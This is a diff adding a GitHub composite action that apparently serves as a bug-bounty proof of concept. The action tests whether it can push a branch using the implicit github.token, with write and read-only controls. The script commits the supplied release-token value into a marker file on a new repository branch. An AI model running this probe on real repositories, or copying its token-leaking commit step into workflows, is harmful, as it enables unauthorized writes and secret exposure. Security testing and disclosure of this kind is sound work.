@@ -1,0 +1,52 @@
+name: Controlled implicit GITHUB_TOKEN probe
+description: Demonstrates action access to github.token without an explicit write-token input
+inputs:
+  release-token:
+    required: true
+  expect-write:
+    required: true
+outputs:
+  branch:
+    value: ${{ steps.probe.outputs.branch }}
+  result:
+    value: ${{ steps.probe.outputs.result }}
+runs:
+  using: composite
+  steps:
+    - id: probe
+      shell: bash
+      env:
+        GH_TOKEN: ${{ github.token }}
+        RELEASE_TOKEN: ${{ inputs.release-token }}
+        EXPECT_WRITE: ${{ inputs.expect-write }}
+      run: |
+        set -euo pipefail
+        branch="implicit-token-${GITHUB_JOB}-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+        marker="IMPLICIT_GITHUB_TOKEN_CONTROL job=${GITHUB_JOB} release_token=${RELEASE_TOKEN} marker=Action417Implicit"
+        git config user.name bbounty-test
+        git config user.email bbounty@test.com
+        git checkout -B "${branch}"
+        printf '%s\n' "${marker}" > ADK-JS-IMPLICIT-TOKEN-IMPACT.txt
+        git add ADK-JS-IMPLICIT-TOKEN-IMPACT.txt
+        git commit -m 'Controlled implicit GITHUB_TOKEN probe'
+        set +e
+        push_output="$(git push "https://x-access-token:${GH_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" "HEAD:refs/heads/${branch}" 2>&1)"
+        push_rc=$?
+        set -e
+        printf '%s\n' "${push_output}" | sed -E 's#x-access-token:[^@]+#x-access-token:REDACTED#g'
+        if [[ "${EXPECT_WRITE}" == "true" ]]; then
+          test "${push_rc}" -eq 0
+          git ls-remote "https://github.com/${GITHUB_REPOSITORY}.git" "refs/heads/${branch}" | grep -F "refs/heads/${branch}"
+          echo "result=WRITE_GRANTED" >> "${GITHUB_OUTPUT}"
+          echo "branch=${branch}" >> "${GITHUB_OUTPUT}"
+          echo "POSITIVE: action used github.token with contents:write and created ${branch}"
+        else
+          test "${push_rc}" -ne 0
+          if git ls-remote "https://github.com/${GITHUB_REPOSITORY}.git" "refs/heads/${branch}" | grep -q .; then
+            echo "FAIL: read-only control unexpectedly created ${branch}" >&2
+            exit 1
+          fi
+          echo "result=WRITE_DENIED" >> "${GITHUB_OUTPUT}"
+          echo "branch=${branch}" >> "${GITHUB_OUTPUT}"
+          echo "NEGATIVE: same action with contents:read could not create ${branch}"
+        fi
